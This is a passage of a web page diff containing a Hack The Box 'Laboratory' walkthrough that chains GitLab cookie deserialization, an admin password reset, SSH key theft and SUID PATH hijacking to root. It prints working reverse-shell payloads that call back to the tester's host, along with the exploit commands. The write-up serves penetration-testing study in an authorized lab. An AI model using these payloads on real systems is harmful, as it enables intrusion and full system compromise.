+<pre data-code-bar role="group" tabindex="0" aria-label="ruby code, block 12"><span class="article-code-toolbar" data-language="ruby"></span><code class="language-ruby" data-language="ruby"># ERB is Ruby's templating engine
 # &lt;%= `command` %&gt; executes a shell command when result() is called
 erb = ERB.new("&lt;%= `bash -c 'bash -i &gt;&amp; /dev/tcp/10.10.16.84/4444 0&gt;&amp;1'` %&gt;")
 
@@ -177,36 +177,36 @@ cookie_value = verifier.generate(depr)
 <h3 id="step-10-the-ruby-version-problem-and-how-we-solved-it">Step 10: The Ruby Version Problem and How We Solved It</h3>
 <p><strong>The challenge:</strong> We can't just run this Ruby code anywhere.</p>
 <ul>
-<li>We tried <strong>Ruby 3.3</strong> (system Ruby) - FAILED. <code>ERB</code> objects have singleton classes in Ruby 3.x that prevent Marshal serialization. Error: <code>singleton class can't be dumped</code></li>
+<li>We tried <strong>Ruby 3.3</strong> (system Ruby) - FAILED. <code class="article-code-short">ERB</code> objects have singleton classes in Ruby 3.x that prevent Marshal serialization. Error: <code>singleton class can't be dumped</code></li>
 <li>We tried <strong>Docker with GitLab 12.8.1</strong> (amd64 image) - FAILED. Our Kali machine is ARM64 (Apple Silicon / ARM chip), and the GitLab Docker image is x86-64 only.</li>
 <li>We tried <strong>Ruby 2.7</strong> (arm64 Docker image) - FAILED. Same singleton class issue.</li>
 </ul>
-<p><strong>The solution:</strong> GitLab 12.8.1 uses <strong>Ruby 2.6</strong> (you can see this from the path <code>/opt/gitlab/embedded/lib/ruby/gems/2.6.0/</code>). In Ruby 2.6, <code>ERB</code> objects CAN be Marshal'd. We use an ARM64 Ruby 2.6 Docker image:</p>
-<pre tabindex="0" aria-label="bash code or terminal block 13"><code class="language-bash" data-language="bash">sudo docker pull arm64v8/ruby:2.6-alpine
+<p><strong>The solution:</strong> GitLab 12.8.1 uses <strong>Ruby 2.6</strong> (you can see this from the path <code>/opt/gitlab/embedded/lib/ruby/gems/2.6.0/</code>). In Ruby 2.6, <code class="article-code-short">ERB</code> objects CAN be Marshal'd. We use an ARM64 Ruby 2.6 Docker image:</p>
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 13"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">sudo docker pull arm64v8/ruby:2.6-alpine
 sudo docker run --rm arm64v8/ruby:2.6-alpine sh -c "
   gem install zeitwerk -v 2.6.18 --no-document -q &amp;&amp;
   gem install activesupport -v 6.0.2 --no-document -q &amp;&amp;
   ruby -e '..cookie generation code..'
 "
 </code></pre>
-<p> When something fails, ask "why?" and "what's different about the target environment?" The version mismatch between our attack machine and the target is the reason. match your exploit environment to the target's environment as closely as possible.</p>
+<p> When something fails, ask "why?" and "what's different about the target environment?" The version mismatch between our attack machine and the target is the reason. Match your exploit environment to the target's environment as closely as possible.</p>
 <hr>
 <h3 id="step-11-generate-and-send-the-cookie">Step 11: Generate and Send the Cookie</h3>
 <p>The Docker container outputs our malicious cookie:</p>
-<pre tabindex="0" aria-label="Code or terminal block 14"><code>BAhvOkBBY3RpdmVTdXBwb3J0...--REDACTED_HASH_OR_FLAG
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 14"><span class="article-code-toolbar" data-language="text"></span><code>BAhvOkBBY3RpdmVTdXBwb3J0...--REDACTED_HASH_OR_FLAG
 </code></pre>
 <p>Start a netcat listener:</p>
-<pre tabindex="0" aria-label="bash code or terminal block 15"><code class="language-bash" data-language="bash">nc -lvnp 4444
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 15"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">nc -lvnp 4444
 </code></pre>
 <p>Send the cookie:</p>
-<pre tabindex="0" aria-label="bash code or terminal block 16"><code class="language-bash" data-language="bash">curl -k -s "https://git.laboratory.htb/users/sign_in" \
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 16"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">curl -k -s "https://git.laboratory.htb/users/sign_in" \
   -b "experimentation_subject_id=BAhvOk..." \
   -o /dev/null
 </code></pre>
 <p><strong>Why <code>experimentation_subject_id</code>?</strong> GitLab uses this cookie for A/B testing features. The middleware that reads and deserializes this cookie runs on EVERY request, including unauthenticated ones. This is the attack vector - we don't need to be logged in.</p>
 <p><strong>Why send to <code>/users/sign_in</code>?</strong> It's a publicly accessible endpoint that will trigger the middleware. Any endpoint would work, but this is simple and reliable.</p>
-<p><strong>Result:</strong> Shell as <code>git</code> inside the GitLab Docker container.</p>
-<pre tabindex="0" aria-label="Code or terminal block 17"><code>git@git:~/gitlab-rails/working$ id
+<p><strong>Result:</strong> Shell as <code class="article-code-short">git</code> inside the GitLab Docker container.</p>
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 17"><span class="article-code-toolbar" data-language="text"></span><code>git@git:~/gitlab-rails/working$ id
 uid=998(git) gid=998(git) groups=998(git)
 </code></pre>
 <hr>
@@ -214,7 +214,7 @@ uid=998(git) gid=998(git) groups=998(git)
 <h3 id="step-12-container-enumeration">Step 12: Container Enumeration</h3>
 <p>We're inside a Docker container, not the actual host machine. How do we know?</p>
 <ul>
-<li>No users in <code>/home</code></li>
+<li>No users in <code class="article-code-short">/home</code></li>
 <li><code>/proc/net/fib_trie</code> shows IP <code>172.17.0.2</code> (Docker bridge network)</li>
 <li>The <code>/.dockerenv</code> file exists</li>
 </ul>
@@ -227,10 +227,10 @@ uid=998(git) gid=998(git) groups=998(git)
 </ul>
 <hr>
 <h3 id="step-13-reset-dexter-s-password-via-gitlab-rails-console">Step 13: Reset Dexter's Password via GitLab Rails Console</h3>
-<p>We have access to the GitLab application. The <code>git</code> user can run <code>gitlab-rails console</code> - a direct Ruby interactive console connected to the GitLab database.</p>
-<pre tabindex="0" aria-label="bash code or terminal block 18"><code class="language-bash" data-language="bash">gitlab-rails console
+<p>We have access to the GitLab application. The <code class="article-code-short">git</code> user can run <code>gitlab-rails console</code> - a direct Ruby interactive console connected to the GitLab database.</p>
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 18"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">gitlab-rails console
 </code></pre>
-<pre tabindex="0" aria-label="ruby code or terminal block 19"><code class="language-ruby" data-language="ruby">user = User.where(id: 1).first  # User ID 1 is always the first admin
+<pre data-code-bar role="group" tabindex="0" aria-label="ruby code, block 19"><span class="article-code-toolbar" data-language="ruby"></span><code class="language-ruby" data-language="ruby">user = User.where(id: 1).first  # User ID 1 is always the first admin
 # =&gt; #&lt;User id:1 @dexter&gt;
 user.password = 'REDACTED'
 user.password_confirmation = 'Password123!'
@@ -242,17 +242,17 @@ user.save!
 <hr>
 <h3 id="step-14-extract-dexter-s-ssh-private-key">Step 14: Extract Dexter's SSH Private Key</h3>
 <p>Inside the <code>SecureDocker</code> repository, dexter stored his personal SSH private key at <code>.ssh/id_rsa</code>. We download it.</p>
-<p>This key gives us the ability to SSH directly into the <strong>host machine</strong> (not just the container) as <code>dexter</code>.</p>
+<p>This key gives us the ability to SSH directly into the <strong>host machine</strong> (not just the container) as <code class="article-code-short">dexter</code>.</p>
 <hr>
 <h2 id="phase-5-accessing-the-host-machine">Phase 5: Accessing the Host Machine</h2>
 <h3 id="step-15-the-openssl-3-x-compatibility-issue">Step 15: The OpenSSL 3.x Compatibility Issue</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 20"><code class="language-bash" data-language="bash">ssh -i dexter_.ssh_id_rsa dexter@laboratory.htb
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 20"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">ssh -i dexter_.ssh_id_rsa dexter@laboratory.htb
 # Load key "dexter_.ssh_id_rsa": error in libcrypto: unsupported
 </code></pre>
 <p><strong>Why does this fail?</strong> Our Kali Linux has OpenSSL 3.6.2 installed. OpenSSL 3.x has stricter security policies and removed support for certain legacy key operations. Dexter's SSH key was generated on the target machine (Ubuntu 20.04 with an older OpenSSL), and something about the key's format or parameters doesn't meet OpenSSL 3's requirements.</p>
 <p><strong>The fix - use Python's Paramiko library:</strong></p>
 <p>Paramiko is Python's SSH implementation. It uses the <code>cryptography</code> Python library (which has its own key handling) rather than calling the system's OpenSSL directly. This bypasses the compatibility issue entirely.</p>
-<pre tabindex="0" aria-label="python code or terminal block 21"><code class="language-python" data-language="python">import paramiko
+<pre data-code-bar role="group" tabindex="0" aria-label="python code, block 21"><span class="article-code-toolbar" data-language="python"></span><code class="language-python" data-language="python">import paramiko
 k = paramiko.RSAKey.from_private_key_file('/home/kali/Downloads/htb/dexter_.ssh_id_rsa')
 c = paramiko.SSHClient()
 c.set_missing_host_key_policy(paramiko.AutoAddPolicy())
@@ -266,38 +266,38 @@ print(stdout.read().decode())
 <h2 id="phase-6-privilege-escalation-user-to-root">Phase 6: Privilege Escalation (User to Root)</h2>
 <h3 id="step-16-enumerate-suid-binaries">Step 16: Enumerate SUID Binaries</h3>
 <p>SUID (Set User ID) binaries run as their <strong>owner</strong> regardless of who executes them. A binary owned by root with SUID set will run as root even if a regular user executes it.</p>
-<pre tabindex="0" aria-label="bash code or terminal block 22"><code class="language-bash" data-language="bash">find / -perm -4000 -user root -ls 2&gt;/dev/null
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 22"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">find / -perm -4000 -user root -ls 2&gt;/dev/null
 </code></pre>
 <p>The interesting result:</p>
-<pre tabindex="0" aria-label="Code or terminal block 23"><code>7838  20 -rwsr-xr-x  1 root  dexter  16720  Aug 28 2020  /usr/local/bin/docker-security
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 23"><span class="article-code-toolbar" data-language="text"></span><code>7838  20 -rwsr-xr-x  1 root  dexter  16720  Aug 28 2020  /usr/local/bin/docker-security
 </code></pre>
-<p>Note: this binary is owned by <code>root</code> (runs as root when executed) but is in the <code>dexter</code> group (dexter can execute it). It's only 16KB - this is a custom binary, not a standard system tool.</p>
+<p>Note: this binary is owned by <code class="article-code-short">root</code> (runs as root when executed) but is in the <code class="article-code-short">dexter</code> group (dexter can execute it). It's only 16KB - this is a custom binary, not a standard system tool.</p>
 <p> Standard system SUID binaries (sudo, passwd, etc.) are well-audited and hard to exploit. Custom SUID binaries written by the box creator are almost always intentionally vulnerable. A 16KB custom SUID binary called <code>docker-security</code> is a massive warning sign and should be the first thing you analyze.</p>
 <hr>
 <h3 id="step-17-analyze-the-suid-binary-with-ltrace">Step 17: Analyze the SUID Binary with ltrace</h3>
-<p><code>ltrace</code> intercepts library calls made by a program. For this binary:</p>
-<pre tabindex="0" aria-label="bash code or terminal block 24"><code class="language-bash" data-language="bash">ltrace docker-security
+<p><code class="article-code-short">ltrace</code> intercepts library calls made by a program. For this binary:</p>
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 24"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">ltrace docker-security
 </code></pre>
 <p>Output:</p>
-<pre tabindex="0" aria-label="Code or terminal block 25"><code>setuid(0)
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 25"><span class="article-code-toolbar" data-language="text"></span><code>setuid(0)
 setgid(0)
 system("chmod 700 /usr/bin/docker"...)
 system("chmod 660 /var/run/docker.sock"...)
 </code></pre>
 <p><strong>The vulnerability revealed:</strong></p>
-<p>The binary calls <code>system("chmod 700 /usr/bin/docker")</code> - it runs <code>chmod</code> <strong>without a full path</strong>. When a program calls <code>system("chmod")</code>, Linux searches for <code>chmod</code> in the directories listed in the <code>PATH</code> environment variable, <strong>in order</strong>.</p>
-<p>If we control the PATH variable, we control which <code>chmod</code> binary gets executed.</p>
+<p>The binary calls <code>system("chmod 700 /usr/bin/docker")</code> - it runs <code class="article-code-short">chmod</code> <strong>without a full path</strong>. When a program calls <code>system("chmod")</code>, Linux searches for <code class="article-code-short">chmod</code> in the directories listed in the <code class="article-code-short">PATH</code> environment variable, <strong>in order</strong>.</p>
+<p>If we control the PATH variable, we control which <code class="article-code-short">chmod</code> binary gets executed.</p>
 <hr>
 <h3 id="step-18-path-hijack-the-attack">Step 18: PATH Hijack: The Attack</h3>
 <p><strong>The concept:</strong></p>
 <p>The binary does (pseudocode):</p>
-<pre tabindex="0" aria-label="Code or terminal block 26"><code>setuid(0)     ← become root
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 26"><span class="article-code-toolbar" data-language="text"></span><code>setuid(0)     ← become root
 setgid(0)     ← become root group
 system("chmod 700 /usr/bin/docker")  ← runs "chmod" from PATH
 </code></pre>
-<p>If we create our own script called <code>chmod</code> in <code>/tmp</code> and put <code>/tmp</code> FIRST in the PATH, then when <code>docker-security</code> runs <code>chmod</code>, it runs OUR <code>chmod</code> instead of <code>/usr/bin/chmod</code>. And since <code>docker-security</code> has already called <code>setuid(0)</code>, our script runs as root.</p>
+<p>If we create our own script called <code class="article-code-short">chmod</code> in <code class="article-code-short">/tmp</code> and put <code class="article-code-short">/tmp</code> FIRST in the PATH, then when <code>docker-security</code> runs <code class="article-code-short">chmod</code>, it runs OUR <code class="article-code-short">chmod</code> instead of <code>/usr/bin/chmod</code>. And since <code>docker-security</code> has already called <code>setuid(0)</code>, our script runs as root.</p>
 <p><strong>The exploit:</strong></p>
-<pre tabindex="0" aria-label="python code or terminal block 27"><code class="language-python" data-language="python"># Via paramiko since we can't easily SSH interactively
+<pre data-code-bar role="group" tabindex="0" aria-label="python code, block 27"><span class="article-code-toolbar" data-language="python"></span><code class="language-python" data-language="python"># Via paramiko since we can't easily SSH interactively
 cmds = """
 printf '#!/bin/bash\nbash -i &gt;&amp; /dev/tcp/10.10.16.84/5555 0&gt;&amp;1\n' &gt; /tmp/chmod
 chmod +x /tmp/chmod
@@ -307,19 +307,19 @@ export PATH=/tmp:$PATH
 </code></pre>
 <p><strong>Breaking this down:</strong></p>
 <ol>
-<li><code>printf '#!/bin/bash\nbash...' &gt; /tmp/chmod</code> : create a script named <code>chmod</code> that opens a reverse shell. The <code>#!/bin/bash</code> shebang is REQUIRED - without it, the system uses <code>/bin/sh</code> which doesn't support <code>&gt;&amp;</code> redirect syntax.</li>
-<li><code>chmod +x /tmp/chmod</code> : make our fake chmod executable (using the REAL chmod, since PATH hasn't been changed yet)</li>
-<li><code>export PATH=/tmp:$PATH</code> : prepend <code>/tmp</code> to PATH so our fake chmod is found first</li>
-<li><code>/usr/local/bin/docker-security</code> : trigger the exploit</li>
+<li><code>printf '#!/bin/bash\nbash...' &gt; /tmp/chmod</code>: create a script named <code class="article-code-short">chmod</code> that opens a reverse shell. The <code>#!/bin/bash</code> shebang is REQUIRED - without it, the system uses <code class="article-code-short">/bin/sh</code> which doesn't support <code class="article-code-short">&gt;&amp;</code> redirect syntax.</li>
+<li><code>chmod +x /tmp/chmod</code>: make our fake chmod executable (using the REAL chmod, since PATH hasn't been changed yet)</li>
+<li><code>export PATH=/tmp:$PATH</code>: prepend <code class="article-code-short">/tmp</code> to PATH so our fake chmod is found first</li>
+<li><code>/usr/local/bin/docker-security</code>: trigger the exploit</li>
 </ol>
 <p><strong>Result:</strong></p>
-<pre tabindex="0" aria-label="Code or terminal block 28"><code>root@laboratory:~# id
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 28"><span class="article-code-toolbar" data-language="text"></span><code>root@laboratory:~# id
 uid=0(root) gid=0(root) groups=0(root),1000(dexter)
 </code></pre>
 <p><strong>Root flag:</strong> <code>17d585[redacted]11843934f7</code></p>
 <hr>
 <h2 id="summary-of-the-full-attack-chain">Summary of the Full Attack Chain</h2>
-<pre tabindex="0" aria-label="Code or terminal block 29"><code>[ATTACKER] nmap scan
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 29"><span class="article-code-toolbar" data-language="text"></span><code>[ATTACKER] nmap scan
     → Discovers ports 22, 80, 443
     → TLS cert reveals git.laboratory.htb
 
@@ -356,35 +356,34 @@ uid=0(root) gid=0(root) groups=0(root),1000(dexter)
 <h3 id="1-certificates-leak-information">1. Certificates leak information</h3>
 <p>TLS certs often contain internal hostnames in SAN fields. Check them with nmap or <code>openssl s_client</code>.</p>
 <h3 id="2-version-numbers-are-everything">2. Version numbers are everything</h3>
-<p>Knowing the exact software version turns "there's a web app here" into "there's a specific CVE here". fingerprint software versions.</p>
+<p>Knowing the exact software version turns "there's a web app here" into "there's a specific CVE here". Fingerprint software versions.</p>
 <h3 id="3-file-reads-can-escalate-to-rce">3. File reads can escalate to RCE</h3>
 <p>An arbitrary file read vulnerability sounds less scary than RCE, but if you can read the right file (like Rails <code>secrets.yml</code> or SSH private keys), it becomes effectively equivalent to RCE.</p>
 <h3 id="4-match-your-environment-to-the-target">4. Match your environment to the target</h3>
-<p>The deserialization exploit failed in Ruby 2.7 but worked in Ruby 2.6 because that's what the TARGET runs. research what runtime version the target uses and replicate it.</p>
+<p>The deserialization exploit failed in Ruby 2.7 but worked in Ruby 2.6 because that's what the TARGET runs. Research what runtime version the target uses and replicate it.</p>
 <h3 id="5-docker-containers-are-not-the-end">5. Docker containers are not the end</h3>
 <p>Getting a shell inside a container isn't the end of the exploit chain. Use the container's privileged access to its application (GitLab in this case) to pivot to the host.</p>
 <h3 id="6-suid-binaries-with-relative-paths-path-hijack">6. SUID binaries with relative paths = PATH hijack</h3>
-<p>Any SUID binary that calls <code>system("program")</code> without a full path like <code>system("/usr/bin/program")</code> is vulnerable to PATH hijacking. <code>ltrace</code> and <code>strace</code> are your best friends for finding these.</p>
+<p>Any SUID binary that calls <code>system("program")</code> without a full path like <code>system("/usr/bin/program")</code> is vulnerable to PATH hijacking. <code class="article-code-short">ltrace</code> and <code class="article-code-short">strace</code> are your best friends for finding these.</p>
 <h3 id="7-tools-fail-goals-don-t-change">7. Tools fail, goals don't change</h3>
-<p>When <code>ssh</code> failed with OpenSSL 3.x errors, the goal was still "authenticate as dexter via SSH key". Python's Paramiko achieved the same goal with a different tool.</p>14:["$","div",null,{"className":"article-layout shell","children":[["$","aside",null,{"className":"article-context","aria-label":"Article context","data-motion":"fade","children":[["$","$L2b",null,{"headings":[{"id":"before-you-start","label":"Before you start"},{"id":"phase-1-reconnaissance","label":"Phase 1: Reconnaissance"},{"id":"phase-2-enumeration","label":"Phase 2: Enumeration"},{"id":"phase-3-exploitation-getting-a-foothold","label":"Phase 3: Exploitation (Getting a Foothold)"},{"id":"phase-4-post-exploitation-inside-the-container","label":"Phase 4: Post-Exploitation (Inside the Container)"},{"id":"phase-5-accessing-the-host-machine","label":"Phase 5: Accessing the Host Machine"},{"id":"phase-6-privilege-escalation-user-to-root","label":"Phase 6: Privilege Escalation (User to Root)"},{"id":"summary-of-the-full-attack-chain","label":"Summary of the Full Attack Chain"},{"id":"key-lessons-and-takeaways","label":"Key Lessons and Takeaways"}]}],["$","div",null,{"className":"article-provenance","children":[["$","span",null,{"children":"Source"}],["$","p",null,{"children":"Technical source and supporting notes."}],["$","a",null,{"href":"https://github.com/CyberKareem/OSWE-Prep/blob/f73400434e3214a8b51a311c71fd49332ca5c718/HTB-Laboratory.md","target":"_blank","rel":"nofollow noopener noreferrer","children":["Immutable source revision",["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}],["$","small",null,{"children":["CyberKareem/OSWE-Prep",", commit f73400434e32",""]}]]}],[["$","div","source-context-0",{"className":"article-review-note article-review-source-context","children":[["$","span",null,{"children":"Source context"}],["$","p",null,{"children":"Based on Abdullah Kareem's public preparation notes and edited for clarity. Commands and technical claims remain tied to the documented lab and tool versions; this page does not add new solution steps or imply Hack The Box endorsement."}],null]}],["$","div","editorial-correction-1",{"className":"article-review-note article-review-editorial-correction","children":[["$","span",null,{"children":"Reusable artifacts removed"}],["$","p",null,{"children":"5 redacted retired-lab artifact occurrences were replaced with descriptive placeholders while preserving the attack method, including credentials, keys, tickets, hashes, flags, private links, or encoded material."}],null]}]]]}],["$","div",null,{"className":"article-prose","dangerouslySetInnerHTML":{"__html":"$2c"}}]]}]
-15:["$","section",null,{"className":"article-thread shell","aria-labelledby":"article-thread-title","children":[["$","header",null,{"className":"article-thread-heading","children":[["$","p",null,{"className":"section-kicker","children":"Further reading"}],["$","h2",null,{"id":"article-thread-title","children":"Evidence connected to this article."}]]}],["$","nav",null,{"aria-label":"Evidence connected to this article","children":["$","ol",null,{"className":"article-thread-list","role":"list","children":[["$","li","Authorized lab collection-/writing/?category=labs#writing-search-title",{"children":["$","$Ld",null,{"href":"/writing/?category=labs#writing-search-title","children":[["$","span",null,{"className":"article-thread-index","aria-hidden":"true","children":"01"}],["$","span",null,{"className":"article-thread-copy","children":[["$","small",null,{"children":"Authorized lab collection"}],["$","strong",null,{"children":"Retired Hack The Box walkthroughs"}],["$","span",null,{"children":"Browse retired-machine notes under the same authorization boundary."}]]}],["$","span",null,{"className":"article-thread-arrow","aria-hidden":"true","children":"→"}]]}]}],["$","li","Hack The Box walkthrough-/writing/hackthebox-crossfit-walkthrough",{"children":["$","$Ld",null,{"href":"/writing/hackthebox-crossfit-walkthrough","children":[["$","span",null,{"className":"article-thread-index","aria-hidden":"true","children":"02"}],["$","span",null,{"className":"article-thread-copy","children":[["$","small",null,{"children":"Hack The Box walkthrough"}],["$","strong",null,{"children":"Hack The Box: CrossFit Walkthrough"}],["$","span",null,{"children":"More in Hack The Box."}]]}],["$","span",null,{"className":"article-thread-arrow","aria-hidden":"true","children":"→"}]]}]}],["$","li","Hack The Box walkthrough-/writing/hackthebox-codeparttwo-walkthrough",{"children":["$","$Ld",null,{"href":"/writing/hackthebox-codeparttwo-walkthrough","children":[["$","span",null,{"className":"article-thread-index","aria-hidden":"true","children":"03"}],["$","span",null,{"className":"article-thread-copy","children":[["$","small",null,{"children":"Hack The Box walkthrough"}],["$","strong",null,{"children":"Hack The Box: CodePartTwo Walkthrough"}],["$","span",null,{"children":"More in Hack The Box."}]]}],["$","span",null,{"className":"article-thread-arrow","aria-hidden":"true","children":"→"}]]}]}]]}]}],["$","a",null,{"className":"article-inline-top","href":"#main-content","children":["Back to article start ",["$","span",null,{"aria-hidden":"true","children":"↑"}]]}]]}]
-16:["$","footer",null,{"className":"site-footer","children":[["$","div",null,{"className":"shell footer-main","children":[["$","div",null,{"children":[["$","$Ld",null,{"className":"brand footer-brand","href":"/","prefetch":false,"children":[["$","span",null,{"className":"recon-prism-chip","children":["$","svg",null,{"className":"recon-prism-mark","viewBox":"0 0 116 100","fill":"none","aria-hidden":"true","children":[["$","g",null,{"className":"recon-prism-glyph","children":[["$","path",null,{"d":"M14 30 L33 50 L14 70","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}],["$","path",null,{"d":"M48 24 V76 M48 50 L72 24 M48 50 L72 76","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}]]}],["$","rect",null,{"className":"recon-prism-cursor","x":"86","y":"54","width":"16","height":"22","rx":"2","fill":"currentColor"}]]}]}],["$","span",null,{"children":"CyberKareem"}]]}],["$","p",null,{"children":"Abdullah Kareem · Penetration Tester · Security Researcher"}],["$","a",null,{"className":"footer-email","href":"mailto:info@cyberkareem.com","children":"info@cyberkareem.com"}]]}],["$","div",null,{"className":"footer-link-groups","children":[["$","nav",null,{"className":"footer-site-nav","aria-label":"Site pages","children":[["$","$Ld","Projects",{"href":"/projects","prefetch":false,"children":"Projects"}],["$","$Ld","Research",{"href":"/research","prefetch":false,"children":"Research"}],["$","$Ld","Writing",{"href":"/writing","prefetch":false,"children":"Writing"}],["$","$Ld","Services",{"href":"/services","prefetch":false,"children":"Services"}],["$","$Ld","Contact",{"href":"/contact","prefetch":false,"children":"Contact"}],["$","$Ld","Policies",{"href":"/policies","prefetch":false,"children":"Policies"}]]}],["$","nav",null,{"className":"social-links","aria-label":"Contact and public profiles","children":[["$","a","LinkedIn",{"href":"https://www.linkedin.com/in/cyberkareem/","target":"_blank","rel":"noreferrer","children":["LinkedIn"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}],["$","a","GitHub",{"href":"https://github.com/CyberKareem","target":"_blank","rel":"noreferrer","children":["GitHub"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}],["$","a","X",{"href":"https://x.com/cyberkareem","target":"_blank","rel":"noreferrer","children":["X"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}]]}]]}]]}],["$","div",null,{"className":"shell footer-bottom","children":["$","span",null,{"children":"© 2026 Abdullah Kareem"}]}]]}]
-2d:T58b,{"@context":"https://schema.org","@graph":[{"@type":"BlogPosting","@id":"https://cyberkareem.com/writing/hackthebox-laboratory-walkthrough/#article","headline":"Hack The Box: Laboratory Walkthrough","description":"Authenticated GitLab path traversal leaks the Rails signing secret for deserialization RCE, private project data provides host SSH access, and a SUID binary's relative command call enables PATH hijacking to root.","url":"https://cyberkareem.com/writing/hackthebox-laboratory-walkthrough/","datePublished":"2026-06-11T12:55:01.000Z","dateModified":"2026-06-11T12:55:01.000Z","wordCount":2604,"articleSection":"Hack The Box","isBasedOn":"https://github.com/CyberKareem/OSWE-Prep/blob/f73400434e3214a8b51a311c71fd49332ca5c718/HTB-Laboratory.md","author":{"@id":"https://cyberkareem.com/#person"},"publisher":{"@id":"https://cyberkareem.com/#person"},"image":"https://cyberkareem.com/social/v2/writing/hackthebox-laboratory-walkthrough.png","mainEntityOfPage":"https://cyberkareem.com/writing/hackthebox-laboratory-walkthrough/"},{"@type":"BreadcrumbList","itemListElement":[{"@type":"ListItem","position":1,"name":"Home","item":"https://cyberkareem.com/"},{"@type":"ListItem","position":2,"name":"Writing","item":"https://cyberkareem.com/writing/"},{"@type":"ListItem","position":3,"name":"Hack The Box: Laboratory Walkthrough","item":"https://cyberkareem.com/writing/hackthebox-laboratory-walkthrough/"}]}]}17:["$","script",null,{"type":"application/ld+json","dangerouslySetInnerHTML":{"__html":"$2d"}}]
-18:["$","link","0",{"rel":"stylesheet","href":"/_next/static/css/e41a53810bf6bdce.css","precedence":"next"}]
-19:["$","$L2e",null,{"children":["$","$1f",null,{"name":"Next.MetadataOutlet","children":"$@2f"}]}]
-20:["$","meta","34",{"name":"twitter:image:height","content":"630"}]
-21:["$","link","35",{"rel":"icon","href":"/favicon.ico","type":"image/x-icon","sizes":"32x32"}]
-22:["$","link","36",{"rel":"icon","href":"/icon.svg","type":"image/svg+xml"}]
-23:["$","link","37",{"rel":"icon","href":"/icon-192.png","type":"image/png","sizes":"192x192"}]
-24:["$","link","38",{"rel":"icon","href":"/icon-512.png","type":"image/png","sizes":"512x512"}]
-25:["$","link","39",{"rel":"apple-touch-icon","href":"/apple-touch-icon.png","sizes":"180x180"}]
-26:["$","$L30","40",{}]
-29:true
+<p>When <code class="article-code-short">ssh</code> failed with OpenSSL 3.x errors, the goal was still "authenticate as dexter via SSH key". Python's Paramiko achieved the same goal with a different tool.</p>13:["$","div",null,{"className":"article-layout shell","children":[["$","aside",null,{"className":"article-context","aria-label":"Article context","data-motion":"fade","children":[["$","$L28",null,{"children":["$","$L2a",null,{"headings":[{"id":"before-you-start","label":"Before you start"},{"id":"phase-1-reconnaissance","label":"Phase 1: Reconnaissance"},{"id":"phase-2-enumeration","label":"Phase 2: Enumeration"},{"id":"phase-3-exploitation-getting-a-foothold","label":"Phase 3: Exploitation (Getting a Foothold)"},{"id":"phase-4-post-exploitation-inside-the-container","label":"Phase 4: Post-Exploitation (Inside the Container)"},{"id":"phase-5-accessing-the-host-machine","label":"Phase 5: Accessing the Host Machine"},{"id":"phase-6-privilege-escalation-user-to-root","label":"Phase 6: Privilege Escalation (User to Root)"},{"id":"summary-of-the-full-attack-chain","label":"Summary of the Full Attack Chain"},{"id":"key-lessons-and-takeaways","label":"Key Lessons and Takeaways"}]}]}],["$","div",null,{"className":"article-provenance","children":[["$","span",null,{"children":"Source"}],["$","p",null,{"children":"Technical source and supporting notes."}],["$","a",null,{"href":"https://github.com/CyberKareem/OSWE-Prep/blob/f73400434e3214a8b51a311c71fd49332ca5c718/HTB-Laboratory.md","target":"_blank","rel":"nofollow noopener noreferrer","children":["Immutable source revision",["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}],["$","small",null,{"children":[["CyberKareem",[["$","$2","0",{"children":["/",["$","wbr",null,{}],"OSWE-Prep"]}]]],", commit f73400434e32",""]}]]}],[["$","div","source-context-0",{"className":"article-review-note article-review-source-context","children":[["$","span",null,{"children":"Source context"}],["$","p",null,{"children":"Based on Abdullah Kareem's public preparation notes and edited for clarity. Commands and technical claims remain tied to the documented lab and tool versions; this page does not add new solution steps or imply Hack The Box endorsement."}],null]}],["$","div","editorial-correction-1",{"className":"article-review-note article-review-editorial-correction","children":[["$","span",null,{"children":"Reusable artifacts removed"}],["$","p",null,{"children":"5 redacted retired-lab artifact occurrences were replaced with descriptive placeholders while preserving the attack method, including credentials, keys, tickets, hashes, flags, private links, or encoded material."}],null]}]]]}],["$","div",null,{"className":"article-prose","dangerouslySetInnerHTML":{"__html":"$2b"}}]]}]
